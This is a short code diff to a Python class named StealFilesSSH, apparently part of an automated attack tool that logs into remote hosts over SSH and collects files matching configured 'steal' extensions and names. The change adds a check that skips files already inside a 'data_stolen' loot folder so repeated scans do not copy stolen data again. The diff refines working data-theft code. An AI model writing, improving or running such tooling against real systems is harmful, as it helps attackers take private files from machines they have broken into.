@@ -48,6 +48,11 @@ class StealFilesSSH:
             logger.error(f"Error connecting to SSH on {ip} with username {username}: {e}")
             raise
 
+    def is_loot_path(self, path):
+        """True for files that live inside an earlier loot folder."""
+        parts = path.replace('\\', '/').split('/')
+        return 'data_stolen' in parts
+
     def find_files(self, ssh, dir_path):
         """
         Find files in the remote directory based on the configuration criteria.
@@ -60,6 +65,10 @@ class StealFilesSSH:
                 if self.shared_data.orchestrator_should_exit :
                     logger.info("File search interrupted.")
                     return []
+                if self.is_loot_path(file):
+                    # Already stolen once. Copying it again nests the loot
+                    # deeper on every scan.
+                    continue
                 if any(file.endswith(ext) for ext in self.shared_data.steal_file_extensions) or \
                    any(file_name in file for file_name in self.shared_data.steal_file_names):
                     matching_files.append(file)
